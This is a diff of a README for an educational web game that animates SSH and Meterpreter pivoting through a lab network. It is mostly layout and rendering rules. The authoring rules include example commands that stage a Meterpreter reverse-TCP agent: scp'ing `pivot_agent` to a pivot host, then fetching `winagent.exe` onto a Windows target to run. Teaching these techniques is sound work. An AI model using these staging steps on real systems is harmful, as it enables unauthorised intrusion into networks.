@@ -23,18 +23,18 @@ There is no framework and no build step. The files load as classic `defer` scrip
   - the quest log (`#qlog`, filled into `#tabs`): one chapter per scene group (`g`), in scene order. Each quest is a link to its hash, with the furthest step seen in this visit; a quest seen to its last step shows a tick. From 1760 px the log is a sticky sidebar left of the game window. Below that it is a menu that opens under the Quests button in the title bar and closes on a pick, Esc or a click outside.
   - the game window, which keeps the map, the narration, the command and the controls in view together:
     - the title bar: the Quests button (menu mode only), the quest title and key
-    - the world map: the SVG floor pattern and its empty layers. It never grows past its design height (480 px); the floor tiles run past the viewBox, so a letterboxed map still shows floor around it.
+    - the world map: the SVG floor pattern and its empty layers. It never grows past its design height (480 px); the floor tiles run past the viewBox, so a letterboxed map still shows floor around it. Below 780 px it scrolls sideways inside its frame: `follow()` eases the scroll toward the moving packet, until you touch or scroll the map yourself, and on a portrait screen a sticky line at the top says "Rotate to see the whole map."
     - the operator's dialog box: the portrait beside the Operator name tag, the step label and the heading, then the text, then the terminal. The terminal is always there and fills the rest of the panel, with a title bar holding Copy; a step without a command says so.
-    - the control bar: previous, Autoplay, Next (the primary button), and the step buttons (steps behind you are filled in). At the far end are the sim clock and Replay step, which reruns the current step's packets; keeping them together shows that Replay step resets that clock, not the quest. Autoplay is a toggle (`aria-pressed`): while it runs it latches down and shows a pause icon, and its label stays "Autoplay". The arrow keys step too; Previous and Next say so in their tooltips.
+    - the control bar: previous, Autoplay, Next (the primary button), and the step buttons (steps behind you are filled in). At the far end are the sim clock and Replay step, which reruns the current step's packets; keeping them together shows that Replay step resets that clock, not the quest. Autoplay is a toggle (`aria-pressed`): while it runs it latches down and shows a pause icon, and its label stays "Autoplay". When the bar doesn't fit on one row, `fitSim()` makes it two: Previous, Autoplay and Next with the clock and Replay step at the right end, then the step buttons on their own row. On a phone, the clock and Replay step take a row of their own. It runs on every quest change and resize, since the number of steps sets the width. The arrow keys step too; Previous and Next say so in their tooltips.
   - From 1200 px the operator panel sits to the right of the map, with the control bar across both. The map takes its full 1000 px first; below 1440 px the panel gets at least 430 px. Below 1200 px the panel sits under the map, and the connection and event tables stack too. The target is a 1920×1080 laptop: the whole game window shows without scrolling at 1920×960, 1536×730 and 1440×800.
   - the connection and event tables
-  - the compendium: the comparison table, the rule of thumb, the references and the legal note
+  - the compendium: the comparison table, the rule of thumb, the references, and the legal note with the repository link on its right
 - `styles.css`: all styles. The page is light only: every colour is a plain token on `:root`, in a muted parchment palette.
-  - Lines have one weight. Every outline, divider and SVG frame (cards, chips, ports, the docking squares) is 4 px; only tiny marks such as legend squares and type badges use 2 px. Small SVG tags (zone names, NO ROUTE, wire numbers) are solid fills with no stroke. A 4 px line stays whole at device scales 1, 1.25, 1.5 and 2; a 3 px or 2.5 px one does not. Don't add 3 px lines.
+  - Lines have one weight. Every outline, divider and SVG frame (cards, chips, ports, connection wires, the docking squares) is 4 px; only tiny marks such as legend squares and type badges use 2 px. Small SVG tags (zone names, the tunnel label, wire numbers) are solid fills with no stroke. A 4 px line stays whole at device scales 1, 1.25, 1.5 and 2; a 3 px or 2.5 px one does not. Don't add 3 px lines.
   - A free-standing box (panel, portrait, terminal, button) has the notched 4 px outline from `--px-o`. Panels add only a hard drop shadow, never a bevel, so all four edges look the same; buttons keep their bevel. A press, or a latched toggle, flips the bevel in place: no button ever moves or changes size, so a row of buttons stays level. Regions inside the game window meet at 4 px dividers, and nothing straddles a divider: name tags sit on panel outlines, or inline as the Operator tag does.
   - Spacing has one set of values. Inside the game window each region insets its content 14 px from the sides. Free-standing panels inset 20 px, a name tag's text lines up with that inset, and panels sit 30 px apart. Table headers stay on one line from 1000 px.
   - Text has the same space on opposite sides of every tag, badge and button, measured to the ink: the top of the capitals, the baseline, and the outer edges of the first and last letters. Descenders don't count. Don't set this space by eye in CSS padding: SVG tags get it from `fitTag()`, HTML badges and name tags from `padInk()`, and a button's label sits in a `<span>` trimmed to its capitals with `text-box`, with `trimSides()` cancelling its side bearings. Each icon's viewBox is cropped to its drawn pixels; the pause icon is the same size as play.
-  - Everything sits on whole pixels. The browser paints text from a whole pixel, with its baseline rounded, so a box at a fraction of a pixel splits the space around its text unevenly. Every line height is a whole number of px, never a ratio; `fitDialog()` keeps the dialog's height even; and the scaled map's height is rounded up. When two boxes are centred against each other, keep the difference in their heights even: the step buttons are 36 px with 21 px digits for that reason. A badge in a table cell is moved onto the grid by `snapX()`.
+  - Everything sits on whole pixels. The browser paints text from a whole pixel, with its baseline rounded, so a box at a fraction of a pixel splits the space around its text unevenly. Every line height is a whole number of px, never a ratio; `fitDialog()` keeps the dialog's height even; and the scaled map's height is rounded up. When two boxes are centred against each other, keep the difference in their heights even: the step buttons are 36 px with 21 px digits for that reason, and a wire's number sits on an 18-unit square, so it shares one centre with its 4-unit wire and 8-unit docking squares. A badge in a table cell is moved onto the grid by `snapX()`.
 - `engine.js`: the sprite ticker, the geometry, the world drawing, the router, the validator, the animation and the dialog box.
 - `assets/sprites/<component>/<anim>/NN.webp`: the sprite frames, at 320 px, as lossless WebP. Each animation has four frames; the character's `face_right` pose has one. Convert a new frame with `cwebp -z 9 -exact`, which keeps every pixel. `assets/favicon.png` is the teal packet as a PNG, because not every browser takes a WebP favicon.
 - `assets/fonts/fonts.css`: VT323 and Press Start 2P, inlined as `data:` URIs, because browsers refuse font files opened from `file://`. Each is the Latin subset Google Fonts serves, byte for byte; the comment at its top gives each source URL and hash. The OFL licences sit beside it.
@@ -50,7 +50,7 @@ Each scene has these fields:
 - `id`: the URL hash. Don't reuse an element id, or the quest link would scroll to it.
 - `g`: the quest log chapter
 - `tab`, `title`, `key`: display text. `tab` is at most 15 characters, so the sidebar fits it beside its tick. A `title` reads "what it is: the commands", and the engine marks each command after the colon (split on " + ") as code. `key` is at most 140 characters.
-- `tl`: the tunnel label: the protocol only, such as `SSH` or `Meterpreter`. It must keep 8 units clear of both cards in the 120-unit gap, and `drawWires()` reports one that doesn't.
+- `tl`: the tunnel label: the protocol only, such as `SSH` or `Meterpreter`. It must keep 8 units clear of both cards in the 100-unit gap, and `drawWires()` reports one that doesn't.
 - `app`: the event-list Type for `data` flights
 - `cmp`: the scene's row in the comparison table, one string per column
 - `dimW`: greys out the target
@@ -64,21 +64,22 @@ A chip is one process. It is written as `{h:'A'|'P'|'W', s:slot 0-2, t:process n
 Each step has these fields:
 
 - `h` / `x`: the heading and the explanation, as HTML whose only markup is `<code>`. `x` is at most 240 characters of text, so it fits the dialog box.
-- `cmd`: the commands, one per line. Each line starts with the prompt of the shell it is typed into: `kali$`, `jump01$`, `msf >`, `meterpreter >` or `C:\>`, then a space. The prompt says where the command runs, so don't add "# on the pivot" comments. The dialog shows the prompts in their own column, and Copy leaves them out. A trailing `# comment` is shown muted.
+- `cmd`: the commands, one per line. Each line starts with the prompt of the shell it is typed into: `kali$`, `jump01$`, `msf >`, `meterpreter >` or `C:\>`, then a space. The prompt says where the command runs, so don't add "# on the pivot" comments. The dialog shows the prompts in their own column. A trailing `# comment` is shown muted. Copy leaves out both, since cmd.exe has no `#` comments. All of a step's commands run on one host: kali (`kali$`, `msf >`, `meterpreter >`), jump01 or ws01. When the story moves to another host, start a new step.
+- `cr` / `lr`: chips to remove (a process that exited) and connection ids to remove (a connection that closed). They apply before the step's own `ca` and `la`.
 - `ca`: chips to add
-- `la`: rows to add to the connection table, each as `[id, 'tun'|'loc'|'new', from, to, note, [fromChip, toChip]]`. The last element names the two processes at the ends, and every row is drawn as a persistent, numbered wire between them. A `tun` row is drawn as the tunnel: a teal band with a moving centre line, and the `tl` label sits above each cable it rides.
-- `blk`: shows the "no route" arc. It carries forward to later steps.
+- `la`: rows to add to the connection table, each as `[id, 'tun'|'loc'|'new'|'file', from, to, note, [fromChip, toChip]]`. The last element names the two processes at the ends, and every row is drawn as a persistent, numbered wire between them. A `tun` row is drawn as the tunnel: a teal band with a moving centre line, and the `tl` label sits above each cable it rides.
 - `rl`: per-chip overrides, `{chipId: {t?, sk?, l?, n?}}`. These carry forward.
 - `hl`: chips to highlight
 - `f`: packet flights
 
-A flight is written as `{p:[anchors], t:label, k:'tun'|'loc'|'new'|'data', x:1 if dropped, xt:drop text, par:1 to run with the previous flight, y:event type override}`.
+A flight is written as `{p:[anchors], t:label, k:'tun'|'loc'|'new'|'data'|'file', x:1 if dropped, xt:drop text, par:1 to run with the previous flight, y:event type override}`.
 
-Anchors are usually just chip ids, such as `['a1','a2','p1','w1']`. The router inserts the NIC ports between hosts. Name a fixed point only where the path must end or turn somewhere other than a process:
+Anchors are usually just chip ids, such as `['a1','a2','p1','w1']`. The router inserts the NIC ports between hosts. Name a fixed point only where the path must end somewhere other than a process:
 
 - `Ae`, `Pl`, `Pr`, `We`: the NIC ports. Use these for packets the kernel answers, such as an RST or an ICMP echo.
-- `At`, `Wt`: the lane tops, where a "no route" attempt leaves a host
-- `xA`, `xW`: points along the "no route" arc
+- `Ak`, `Wk`: the kernel of kali or ws01, for a "no route" attempt. With no route, the sender's own kernel refuses the packet before it reaches any port (`connect()` fails with "Network is unreachable"), so the attempt leaves its process the way a connection would, down the lane toward the port, and drops at a small red X short of the port: `{p:['a1','Ak'],k:'new',x:1,xt:'no route'}`. The packet shakes at the X before it fades, its trail stays whole, and its drop text sits under the process.
+
+A file copy is modelled like any other traffic: scp is a chip on the host that runs it, the copy is a `file` row in the Links table ("File copy") from scp to sshd on jump01, and its packets are `file` flights between those two chips, drawn as gold packets. When the copy ends, the next step removes the scp chip with `cr` and the row with `lr`. A `file` wire runs like any connection, and wire numbers sit above every wire.
 
 ### Engine
 
@@ -86,29 +87,31 @@ Anchors are usually just chip ids, such as `['a1','a2','p1','w1']`. The router i
   - Any element with `data-spr="<component>/<anim>"` shows that animation, and one ticker (`TICK`, 140 ms) advances them all.
   - `data-still` pins frame 00, and `data-once` plays an animation once and holds its last frame. `setSpr()` changes an element's animation.
   - With reduced motion the ticker never starts, so every sprite rests on frame 00.
-- **Geometry.** `HOST`, `NIC`, `SY`, `CY`, `CARD` and `ARC` describe the lab in a 1000×480 viewBox. `ART` holds each device sprite's art centre inside its 320 px frame, measured from the opaque pixels of every frame, so `drawLab()` can centre the art in its icon box; measure it again if the sprites change. The chip slots in `SY` are 44 units apart, so a link between two processes on one host has room to show. Chips sit centred in their card: `card()` insets them by `PAD` (26) on both sides, and a side that faces a cable carries its lane down the middle of that inset, so give a card more width rather than trimming one side. Its width follows its widest chip text; check that before narrowing it. `ZONE` frames the cards with equal margins, meeting under the pivot's centre. Zone outlines are drawn by `zoneOutline()` as 4-unit pixel dashes, not an SVG `stroke-dasharray`: every corner is a solid L, and each side spreads whole dashes evenly between its corners, so the two zones' facing sides line up. Cards and zone tags sit 10 units inside the dashes on every side. Every card reads the same way: the hostname, as in its shell prompt, then "role · OS family", then its NICs, and the text block is centred in the header, as the icon is. Every tag on the map (zone names, NO ROUTE, the tunnel label, packet labels) is 17 px text with `TAGP` units of space on every side, so they share one plate height. `drawLab()` draws the zones, cards, device sprites, cables and ports from these constants.
-- **Cables and connections.** A cable is the physical link: a thin muted line, with a small hollow port at each NIC. It stays quiet so the connections drawn over it stand out. Each connection is a coloured line with a square where it docks on each process; the tunnel is the bold teal band.
+- **Geometry.** `HOST`, `NIC`, `SY`, `CY` and `CARD` describe the lab in a 1000×480 viewBox. `ART` holds each device sprite's art centre inside its 320 px frame, measured from the opaque pixels of every frame, so `drawLab()` can centre the art in its icon box; measure it again if the sprites change. The chip slots in `SY` are 44 units apart, so a link between two processes on one host has room to show. Chips sit centred in their card: `card()` insets them by `PAD` (26) on both sides, and a side that faces a cable carries its lane down the middle of that inset, so give a card more width rather than trimming one side. The three cards share one width, `CW` (250), with `GAPW` (100) between them; it follows the widest chip text on any card, now kali's, so check that before narrowing it, and keep a chip's text within it. `ZONE` frames the cards with equal margins, meeting under the pivot's centre. The map is centred in the viewBox, 24 units from the zone dashes to the top and to the bottom. Keep `CY`, `SY` and `CARD.y` even: packets move on a 2-unit grid, so an odd height puts them a unit off the cable. Zone outlines are drawn by `zoneOutline()` as 4-unit pixel dashes, not an SVG `stroke-dasharray`: every corner is a solid L, and each side spreads whole dashes evenly between its corners, so the two zones' facing sides line up. Cards and zone tags sit 10 units inside the dashes on every side. Every card reads the same way: the hostname, as in its shell prompt, then "role · OS family", then its NICs, and the text block is centred in the header, as the icon is. Every tag on the map (zone names, NO ROUTE, the tunnel label, packet labels) is 17 px text with `TAGP` units of space on every side, so they share one plate height. `drawLab()` draws the zones, cards, device sprites, cables and ports from these constants.
+- **Cables and connections.** A cable is the physical link: a thin muted line, with a small hollow port at each NIC. It stays quiet so the connections drawn over it stand out. Each connection is a coloured line with a square where it docks on each process; the tunnel is the bold teal band. A file copy is a gold wire. Every connection runs down the middle of its lanes and through the centre of the ports, so no two connections may share a stretch of line; a scene orders its steps to keep them apart. Each wire's number sits on its longest stretch that is clear of every process and every other number. A packet leaves a trail that fades to a faint line (`TRAIL`) and stays until the step changes or is replayed, so a step you missed still shows where its packets went; a refused packet's trail doesn't fade.
 - **`route()` and `expand()`.**
   - Paths to another host leave a chip from its side, run along a lane inside the card to the cable, and go out through the port.
-  - Two chips on one host are joined by a short vertical link through the gap between them.
+  - Two chips on one host are joined by a short vertical link through the gap between them, centred on both chips. Every such link on a host takes that middle, so `validate()` reports two connections on one host that span the same gap.
+  - A data flight rides the connections it crosses, so it follows their wires hop by hop; a hop with no row (two roles of one process) runs down the middle. `routeFlight()` routes every flight.
   - Wires and trails sit under the chips. Their ends are trimmed to the chip edges, so packets dock at the process.
   - The receiving chip flashes when a packet arrives or passes through.
   - Device sprites follow the traffic. The host that holds a packet's destination shows `receive`, any other host the packet is inside shows `transmit`, and `dimW` shows the target as `disconnected`.
 - **`validate()`.** It runs on load and calls `console.error` in these cases:
-  - a flight, `hl`, `rl` or wire uses a chip before it is added;
+  - a flight, `hl`, `rl` or wire uses a chip that is not on the map, or `cr`/`lr` removes something that isn't there;
   - two chips share a slot;
-  - a same-host link would cross another chip;
+  - a same-host link would cross another chip, two connections on one host would overlap, or two connections share a stretch of line;
   - a `key` is over 140 characters, a `tab` over 15, or an `x` over 240;
-  - a command line doesn't start with one of the prompts.
+  - a command line doesn't start with one of the prompts, or one step's commands run on two hosts.
 - **Rendering.**
   - `stateAt()` builds a step's state by replaying the steps before it.
-  - `play()` animates the flights and fills the event list.
+  - `play()` animates the flights and fills the event list. A step's packets wait for its text: `render()` calls `clear()`, which resets the map, the clock and the event list, and `say()` starts `play()` when the typing is done. Reading text while packets move splits your attention, so you read first, then watch.
+  - The typewriter and the packet clock both start on the first frame drawn while the page is visible, so a quest opened in a background tab doesn't play unseen.
   - `render()` redraws everything for the current step.
 - **Dialog box.**
   - `fitDialog()` measures every step of the current quest. The text block gets the height of the longest text, so the terminal always starts at the same place. The dialog gets the height of the largest step, so the control bar never moves, and the terminal fills what is left. It runs on every scene change and on resize.
   - The portrait plays `connect_cable` on the step where a `tun` row first appears, `type` on any other step with a `cmd`, and `face_right` otherwise.
   - `say()` types the explanation over a transparent full copy in `#sx`, which keeps the box's size and gives screen readers the whole text.
-  - The ▼ button, or a click on the text, finishes the typing; pressing ▼ again goes to the next step.
+  - The ▼ button, a click on the text, or Replay step finishes the typing and starts the packets; pressing ▼ again goes to the next step.
 - **Fonts.**
   - VT323: everything you read, including body text, headings, buttons, the quest log, tables, code and every SVG label. Its digits stay clear, which matters for IPs and ports. It has one weight, so `<b>` is drawn as a gold marker stroke.
   - Press Start 2P: only the logo, the panel name tags and the compendium heading, never below 12 px and never in the SVG.
@@ -140,12 +143,20 @@ The page loads nothing from other sites. A Content Security Policy in `index.htm
   - Leave system calls, protocol message names and wire-level terms (connect(), `direct-tcpip`, `tcpip-forward`, channel, TLV, SYN-ACK, RST, loopback) to the packet labels and the tables.
   - A chip's name must match the command on screen. If the command changes tool, rename the chip with `rl` for that step.
   - If a step needs both a connection and its reply chain, split it into two steps.
-- Each quest opens with the problem it solves: something tries and fails, and the NO ROUTE arc or a refusal shows why. Then it shows every command you'd type, in order, including setup such as a handler. A handler that later steps type past runs as a job (`run -j`). Each SSH quest and its Meterpreter twin line up step for step, so the two can be compared.
+- Each quest opens with the problem it solves: something on kali (or ws01) tries and fails, and a "no route" drop or a refusal shows why. The next step checks jump01 (`ifconfig`, `ss`) to show why jump01 can help. Its first sentence states the access you start with, as Metasploit's own pivoting guide does: "You can log in to jump01 with ssh", plus "and run commands on ws01" in the reverse quests. That access is a given, so the quests never show how it was won.
+- From there, a quest shows every command you'd type, in order, including setup such as a handler. A handler that later steps type past runs as a job (`run -j`). Every payload follows one order: start its handler, then build it, copy it to its host and run it, each host in its own step. A copy may not share a line with another connection, so it happens before the tunnel opens, or rides the tunnel. `pivot_agent` goes to jump01 before the tunnel, with `kali$ scp pivot_agent operator@198.51.100.20:` over your ssh account. ws01 can't reach kali, so `winagent.exe` stops at jump01 first. In ssh-remote, scp copies it there before `ssh -R`; in msf-reverse, the session is already up, so `meterpreter > upload winagent.exe` sends it through the tunnel. Then, in its own step, `C:\> scp operator@10.40.10.5:winagent.exe C:\winagent.exe` fetches it from sshd on jump01's internal address. Both reverse quests copy, fetch, open the forward, then run. scp keeps the map to processes already there: sshd on jump01, and scp, which Windows 10 and later ship as part of OpenSSH.
+- Every Meterpreter quest opens its own tunnel in the same three steps: "The handler waits for jump01", "scp copies `pivot_agent` to jump01", then "jump01 connects to kali". sshd is on jump01's card from step 1, since you can log in with ssh. This is the counterpart of the `ssh` login.
+- Each SSH quest and its Meterpreter twin tell the same story in the same order, so the two can be compared. The Meterpreter one adds the three tunnel steps. The reverse twins use the same payload (`windows/x64/meterpreter/reverse_tcp`, `winagent.exe`) and ports: jump01 listens on 9001, and the handler on kali on 4444.
 - Avoid the patterns in Wikipedia's [Signs of AI writing](https://en.wikipedia.org/wiki/Wikipedia:Signs_of_AI_writing):
   - "not X, but Y" contrasts and "Y rather than X". Say what is true: "ws01 sees the connection coming from jump01."
   - lists of three used for effect. A path that really has three hops is fine.
-  - inflated or stock words such as "crucial", "key", "seamless", "robust", "leverage" or "matters", and "serves as" where "is" will do.
+  - inflated or stock words such as "crucial", "key", "pivotal", "seamless", "robust", "leverage", "matters", "additionally", "highlight", "underscore", "ensure", "enhance", "foster", "practical", "clearer" or "quietly".
+  - "serves as", "stands as", "features" or "offers" where "is" or "has" will do.
+  - vague links such as "associated with" or "in connection with". Say who does what.
+  - elegant variation: a new synonym each time a thing comes back. Call it by the same name.
   - trailing "-ing" phrases that add a comment, such as ", ensuring that..." or ", highlighting...".
+  - placeholders such as `<user>` or `<pass>` left in a command. Use the lab's own values (`operator`), and let a tool prompt for a password.
+  - sentences that all run the same length. Mix short ones in.
   - bold for emphasis, em dashes, and curly quotes or apostrophes. Use straight quotes ' and ", escaped as \' inside the scene strings.
 - Every claim needs a primary source: man pages, RFCs, and the tools' own docs.
 - The References section lists only the core sources, one short line each. Add one only for a new tool.
@@ -160,7 +171,7 @@ The page loads nothing from other sites. A Content Security Policy in `index.htm
    - `ligolo-ng`: a TUN interface, so raw packets such as ICMP and SYN scans do cross the tunnel, unlike every SOCKS technique
 
    Add a "carries raw IP?" column to the comparison table.
-2. Improve the phone layout. The workspace currently scrolls sideways below 780 px.
+2. Improve the phone layout. Below 780 px the map scrolls sideways inside its frame (it never goes under 780 px, or its labels would be too small to read). For now `follow()` scrolls it to keep the moving packet in view, and a portrait screen shows "Rotate to see the whole map." A real fix is a portrait layout with the hosts stacked top to bottom, which needs its own geometry.
 
 ## Verify
 
@@ -172,7 +183,8 @@ Check every change before you call it done:
 4. Fail on any console error, uncaught page error, or failed or 4xx request. The scene validator reports through `console.error`, so stepping through every step also checks the scene data.
 5. Check that these still work:
    - hash routing and arrow-key stepping
-   - the ▼ button: the first press finishes the typing, the second goes to the next step
+   - the ▼ button: the first press finishes the typing and starts the packets, the second goes to the next step
+   - a step's packets start only after its text finishes, on load, on a quest pick and on every step; the smoke test checks this on step 1
    - Autoplay, Replay step and Copy; no control-bar button moves when it is held down or when Autoplay toggles
    - the quest log: one chapter per scene group, in scene order; a sidebar at 1920 px, a menu at 1536 px that closes on a pick, Esc or an outside click, and returns focus to the Quests button
    - reduced motion: the text shows at once, and every sprite rests on frame 00
